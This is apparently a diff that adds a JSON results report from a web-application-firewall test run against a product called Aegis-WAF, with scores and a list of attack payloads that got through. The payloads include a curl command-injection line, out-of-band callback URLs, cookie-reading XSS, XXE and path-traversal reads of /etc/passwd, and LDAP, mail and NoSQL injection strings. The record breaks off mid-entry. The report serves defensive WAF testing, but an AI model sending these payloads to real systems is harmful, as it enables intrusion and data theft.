@@ -1,0 +1,3352 @@
+{
+    "date": "Sun Dec 20 23:52:02 2026",
+    "project_name": "Aegis-WAF",
+    "url": "http://example.com:8080",
+    "score": 58.59,
+    "fp": "c6d14d6138601d19d215bb97806bcda3",
+    "args": "--url=http://example.com:8080 --graphqlURL=http://example.com:8080/graphql --workers=1 --addDebugHeader --randomDelay=1 --sendDelay=0 --skipWAFIdentification --noEmailReport --includePayloads --blockStatusCodes=403,413,400 --wafName=Aegis-WAF --reportFormat=json --reportPath=/reports --reportName=gotestwaf --logLevel=info",
+    "summary": {
+        "true_positive_tests": {
+            "score": 60.44,
+            "summary": {
+                "total_sent": 675,
+                "resolved_tests": 675,
+                "blocked_tests": 408,
+                "bypassed_tests": 267,
+                "unresolved_tests": 0,
+                "failed_tests": 0
+            },
+            "api_sec": {
+                "total_sent": 14,
+                "resolved_tests": 14,
+                "blocked_tests": 8,
+                "bypassed_tests": 6,
+                "unresolved_tests": 0,
+                "failed_tests": 0
+            },
+            "app_sec": {
+                "total_sent": 661,
+                "resolved_tests": 661,
+                "blocked_tests": 400,
+                "bypassed_tests": 261,
+                "unresolved_tests": 0,
+                "failed_tests": 0
+            },
+            "test_sets": {
+                "community": {
+                    "community-128kb-rce": {
+                        "percentage": 100,
+                        "sent": 1,
+                        "blocked": 1,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-128kb-sqli": {
+                        "percentage": 100,
+                        "sent": 1,
+                        "blocked": 1,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-128kb-xss": {
+                        "percentage": 100,
+                        "sent": 1,
+                        "blocked": 1,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-16kb-rce": {
+                        "percentage": 100,
+                        "sent": 1,
+                        "blocked": 1,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-16kb-sqli": {
+                        "percentage": 100,
+                        "sent": 1,
+                        "blocked": 1,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-16kb-xss": {
+                        "percentage": 100,
+                        "sent": 1,
+                        "blocked": 1,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-32kb-rce": {
+                        "percentage": 100,
+                        "sent": 1,
+                        "blocked": 1,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-32kb-sqli": {
+                        "percentage": 100,
+                        "sent": 1,
+                        "blocked": 1,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-32kb-xss": {
+                        "percentage": 100,
+                        "sent": 1,
+                        "blocked": 1,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-64kb-rce": {
+                        "percentage": 100,
+                        "sent": 1,
+                        "blocked": 1,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-64kb-sqli": {
+                        "percentage": 100,
+                        "sent": 1,
+                        "blocked": 1,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-64kb-xss": {
+                        "percentage": 100,
+                        "sent": 1,
+                        "blocked": 1,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-8kb-rce": {
+                        "percentage": 100,
+                        "sent": 1,
+                        "blocked": 1,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-8kb-sqli": {
+                        "percentage": 100,
+                        "sent": 1,
+                        "blocked": 1,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-8kb-xss": {
+                        "percentage": 100,
+                        "sent": 1,
+                        "blocked": 1,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-lfi": {
+                        "percentage": 100,
+                        "sent": 8,
+                        "blocked": 8,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-lfi-multipart": {
+                        "percentage": 100,
+                        "sent": 2,
+                        "blocked": 2,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-rce": {
+                        "percentage": 75,
+                        "sent": 4,
+                        "blocked": 3,
+                        "bypassed": 1,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-rce-rawrequests": {
+                        "percentage": 100,
+                        "sent": 3,
+                        "blocked": 3,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-sqli": {
+                        "percentage": 100,
+                        "sent": 12,
+                        "blocked": 12,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-user-agent": {
+                        "percentage": 66.67,
+                        "sent": 9,
+                        "blocked": 6,
+                        "bypassed": 3,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-xss": {
+                        "percentage": 95.19,
+                        "sent": 104,
+                        "blocked": 99,
+                        "bypassed": 5,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "community-xxe": {
+                        "percentage": 50,
+                        "sent": 2,
+                        "blocked": 1,
+                        "bypassed": 1,
+                        "unresolved": 0,
+                        "failed": 0
+                    }
+                },
+                "owasp": {
+                    "crlf": {
+                        "percentage": 85.71,
+                        "sent": 7,
+                        "blocked": 6,
+                        "bypassed": 1,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "ldap-injection": {
+                        "percentage": 33.33,
+                        "sent": 24,
+                        "blocked": 8,
+                        "bypassed": 16,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "mail-injection": {
+                        "percentage": 37.5,
+                        "sent": 24,
+                        "blocked": 9,
+                        "bypassed": 15,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "nosql-injection": {
+                        "percentage": 38,
+                        "sent": 50,
+                        "blocked": 19,
+                        "bypassed": 31,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "path-traversal": {
+                        "percentage": 45,
+                        "sent": 20,
+                        "blocked": 9,
+                        "bypassed": 11,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "rce": {
+                        "percentage": 33.33,
+                        "sent": 6,
+                        "blocked": 2,
+                        "bypassed": 4,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "rce-urlparam": {
+                        "percentage": 55.56,
+                        "sent": 9,
+                        "blocked": 5,
+                        "bypassed": 4,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "rce-urlpath": {
+                        "percentage": 33.33,
+                        "sent": 3,
+                        "blocked": 1,
+                        "bypassed": 2,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "shell-injection": {
+                        "percentage": 40.63,
+                        "sent": 32,
+                        "blocked": 13,
+                        "bypassed": 19,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "sql-injection": {
+                        "percentage": 50,
+                        "sent": 48,
+                        "blocked": 24,
+                        "bypassed": 24,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "ss-include": {
+                        "percentage": 62.5,
+                        "sent": 24,
+                        "blocked": 15,
+                        "bypassed": 9,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "sst-injection": {
+                        "percentage": 54.17,
+                        "sent": 24,
+                        "blocked": 13,
+                        "bypassed": 11,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "xml-injection": {
+                        "percentage": 28.57,
+                        "sent": 7,
+                        "blocked": 2,
+                        "bypassed": 5,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "xss-scripting": {
+                        "percentage": 55.8,
+                        "sent": 224,
+                        "blocked": 125,
+                        "bypassed": 99,
+                        "unresolved": 0,
+                        "failed": 0
+                    }
+                },
+                "owasp-api": {
+                    "graphql": {
+                        "percentage": 0,
+                        "sent": 0,
+                        "blocked": 0,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "graphql-post": {
+                        "percentage": 0,
+                        "sent": 0,
+                        "blocked": 0,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "grpc": {
+                        "percentage": 0,
+                        "sent": 0,
+                        "blocked": 0,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "non-crud": {
+                        "percentage": 100,
+                        "sent": 2,
+                        "blocked": 2,
+                        "bypassed": 0,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "rest": {
+                        "percentage": 57.14,
+                        "sent": 7,
+                        "blocked": 4,
+                        "bypassed": 3,
+                        "unresolved": 0,
+                        "failed": 0
+                    },
+                    "soap": {
+                        "percentage": 40,
+                        "sent": 5,
+                        "blocked": 2,
+                        "bypassed": 3,
+                        "unresolved": 0,
+                        "failed": 0
+                    }
+                }
+            }
+        },
+        "true_negative_tests": {
+            "score": 59.57,
+            "summary": {
+                "total_sent": 141,
+                "resolved_tests": 141,
+                "blocked_tests": 57,
+                "bypassed_tests": 84,
+                "unresolved_tests": 0,
+                "failed_tests": 0
+            },
+            "api_sec": {
+                "total_sent": 0,
+                "resolved_tests": 0,
+                "blocked_tests": 0,
+                "bypassed_tests": 0,
+                "unresolved_tests": 0,
+                "failed_tests": 0
+            },
+            "app_sec": {
+                "total_sent": 141,
+                "resolved_tests": 141,
+                "blocked_tests": 57,
+                "bypassed_tests": 84,
+                "unresolved_tests": 0,
+                "failed_tests": 0
+            },
+            "test_sets": {
+                "false-pos": {
+                    "texts": {
+                        "percentage": 59.57,
+                        "sent": 141,
+                        "blocked": 57,
+                        "bypassed": 84,
+                        "unresolved": 0,
+                        "failed": 0
+                    }
+                }
+            }
+        }
+    },
+    "true_positive_tests_payloads": {
+        "bypassed": [
+            {
+                "payload": "`curl -L http://ⒼⓄⓄⒼⓁⒺ.ⒸⓄⓂ`",
+                "test_set": "community",
+                "test_case": "community-rce",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "http://lmb1ikpej3yys0gqft8lxewm2d89w5qtgh840sp.burpcollaborator.net/6.17.0.RELEASE iPhone12,8 iOS/14.5.1))",
+                "test_set": "community",
+                "test_case": "community-user-agent",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/55.0.2883.87 Safari/537.36 root@w63gecoroprj5um8ypnd7r6in9t0hseg3.interact.sh",
+                "test_set": "community",
+                "test_case": "community-user-agent",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "mercuryboard_user_agent_sql_injection.nasl'",
+                "test_set": "community",
+                "test_case": "community-user-agent",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert?.(document?.cookie)",
+                "test_set": "community",
+                "test_case": "community-xss",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert?.(document?.cookie)",
+                "test_set": "community",
+                "test_case": "community-xss",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "alert?.(document?.cookie)",
+                "test_set": "community",
+                "test_case": "community-xss",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u0026gt;+src+onerror=confirm\u0026amp;lpar;1\u0026amp;rpar;\u0026lt;",
+                "test_set": "community",
+                "test_case": "community-xss",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u0026gt;+src+onerror=confirm\u0026amp;lpar;1\u0026amp;rpar;\u0026lt;",
+                "test_set": "community",
+                "test_case": "community-xss",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c!DOCTYPE foo [ \u003c!ELEMENT foo ANY \u003e\u003c!ENTITY data SYSTEM \"netdoc:/etc/passwd\"\u003e]\u003e\u003cfoo\u003e\u0026data;\u003c/foo\u003e",
+                "test_set": "community",
+                "test_case": "community-xxe",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "%e5%98%8dSet-cookie%3acrlf%3dinjection",
+                "test_set": "owasp",
+                "test_case": "crlf",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "(\u0026(uid=admin)(!(\u0026(1=0)(userPassword=q))))",
+                "test_set": "owasp",
+                "test_case": "ldap-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "(\u0026(uid=admin)(!(\u0026(1=0)(userPassword=q))))",
+                "test_set": "owasp",
+                "test_case": "ldap-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "(\u0026(uid=admin)(!(\u0026(1=0)(userPassword=q))))",
+                "test_set": "owasp",
+                "test_case": "ldap-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "(\u0026(uid=admin)(!(\u0026(1=0)(userPassword=q))))",
+                "test_set": "owasp",
+                "test_case": "ldap-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "*(|(objectclass=*))",
+                "test_set": "owasp",
+                "test_case": "ldap-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "*(|(objectclass=*))",
+                "test_set": "owasp",
+                "test_case": "ldap-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "*(|(objectclass=*))",
+                "test_set": "owasp",
+                "test_case": "ldap-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "*(|(objectclass=*))",
+                "test_set": "owasp",
+                "test_case": "ldap-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "*(|(objectclass=*))",
+                "test_set": "owasp",
+                "test_case": "ldap-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "*(|(objectclass=*))",
+                "test_set": "owasp",
+                "test_case": "ldap-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "userPassword:2.5.13.18:=123",
+                "test_set": "owasp",
+                "test_case": "ldap-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "userPassword:2.5.13.18:=123",
+                "test_set": "owasp",
+                "test_case": "ldap-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "userPassword:2.5.13.18:=123",
+                "test_set": "owasp",
+                "test_case": "ldap-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "userPassword:2.5.13.18:=123",
+                "test_set": "owasp",
+                "test_case": "ldap-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "userPassword:2.5.13.18:=123",
+                "test_set": "owasp",
+                "test_case": "ldap-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "userPassword:2.5.13.18:=123",
+                "test_set": "owasp",
+                "test_case": "ldap-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\r\nV100 CAPABILITY\r\nV101 FETCH 4791",
+                "test_set": "owasp",
+                "test_case": "mail-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\r\nV100 CAPABILITY\r\nV101 FETCH 4791",
+                "test_set": "owasp",
+                "test_case": "mail-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\r\nV100 CAPABILITY\r\nV101 FETCH 4791",
+                "test_set": "owasp",
+                "test_case": "mail-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\r\nV100 CAPABILITY\r\nV101 FETCH 4791",
+                "test_set": "owasp",
+                "test_case": "mail-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\r\nV100 CAPABILITY\r\nV101 FETCH 4791",
+                "test_set": "owasp",
+                "test_case": "mail-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\r\nQUIT\r\n",
+                "test_set": "owasp",
+                "test_case": "mail-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\r\nQUIT\r\n",
+                "test_set": "owasp",
+                "test_case": "mail-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\r\nQUIT\r\n",
+                "test_set": "owasp",
+                "test_case": "mail-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\r\nQUIT\r\n",
+                "test_set": "owasp",
+                "test_case": "mail-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\r\nQUIT\r\n",
+                "test_set": "owasp",
+                "test_case": "mail-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\nRCPT TO: test@evil.com\n",
+                "test_set": "owasp",
+                "test_case": "mail-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\nRCPT TO: test@evil.com\n",
+                "test_set": "owasp",
+                "test_case": "mail-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\nRCPT TO: test@evil.com\n",
+                "test_set": "owasp",
+                "test_case": "mail-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\nRCPT TO: test@evil.com\n",
+                "test_set": "owasp",
+                "test_case": "mail-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\nRCPT TO: test@evil.com\n",
+                "test_set": "owasp",
+                "test_case": "mail-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "db.injection.insert({success:1});",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "db.injection.insert({success:1});",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "db.injection.insert({success:1});",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "db.injection.insert({success:1});",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "db.injection.insert({success:1});",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "true, $where: '99 == 88'",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "true, $where: '99 == 88'",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "true, $where: '99 == 88'",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "true, $where: '99 == 88'",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "true, $where: '99 == 88'",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "', $or: [ {}, { 'order':'order",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "', $or: [ {}, { 'order':'order",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "', $or: [ {}, { 'order':'order",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "', $or: [ {}, { 'order':'order",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "', $or: [ {}, { 'order':'order",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": ";var date = new Date(); do{curDate = new Date();}while(curDate-date",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": ";var date = new Date(); do{curDate = new Date();}while(curDate-date",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": ";var date = new Date(); do{curDate = new Date();}while(curDate-date",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": ";var date = new Date(); do{curDate = new Date();}while(curDate-date",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": ";var date = new Date(); do{curDate = new Date();}while(curDate-date",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": ";var date = new Date(); do{curDate = new Date();}while(curDate-date",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": ";var date = new Date(); do{curDate = new Date();}while(curDate-date",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": ";var date = new Date(); do{curDate = new Date();}while(curDate-date",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "0;var date=new Date(); do{curDate = new Date();}while(curDate-date\u003c10000)",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "0;var date=new Date(); do{curDate = new Date();}while(curDate-date\u003c10000)",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "0;var date=new Date(); do{curDate = new Date();}while(curDate-date\u003c10000)",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "0;var date=new Date(); do{curDate = new Date();}while(curDate-date\u003c10000)",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "0;var date=new Date(); do{curDate = new Date();}while(curDate-date\u003c10000)",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "0;var date=new Date(); do{curDate = new Date();}while(curDate-date\u003c10000)",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "0;var date=new Date(); do{curDate = new Date();}while(curDate-date\u003c10000)",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "0;var date=new Date(); do{curDate = new Date();}while(curDate-date\u003c10000)",
+                "test_set": "owasp",
+                "test_case": "nosql-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "/static/img/../../etc/passwd",
+                "test_set": "owasp",
+                "test_case": "path-traversal",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "/static/img/../../etc/passwd",
+                "test_set": "owasp",
+                "test_case": "path-traversal",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "/static/img/../../etc/passwd",
+                "test_set": "owasp",
+                "test_case": "path-traversal",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "/static/img/../../etc/passwd",
+                "test_set": "owasp",
+                "test_case": "path-traversal",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\\\\::1\\c$\\users\\default\\ntuser.dat",
+                "test_set": "owasp",
+                "test_case": "path-traversal",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\\\\::1\\c$\\users\\default\\ntuser.dat",
+                "test_set": "owasp",
+                "test_case": "path-traversal",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\\\\::1\\c$\\users\\default\\ntuser.dat",
+                "test_set": "owasp",
+                "test_case": "path-traversal",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\\\\::1\\c$\\users\\default\\ntuser.dat",
+                "test_set": "owasp",
+                "test_case": "path-traversal",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\\\\::1\\c$\\users\\default\\ntuser.dat",
+                "test_set": "owasp",
+                "test_case": "path-traversal",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\\\\::1\\c$\\users\\default\\ntuser.dat",
+                "test_set": "owasp",
+                "test_case": "path-traversal",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\\\\::1\\c$\\users\\default\\ntuser.dat",
+                "test_set": "owasp",
+                "test_case": "path-traversal",
+                "encoder": "URL",
+                "placeholder": "URL",
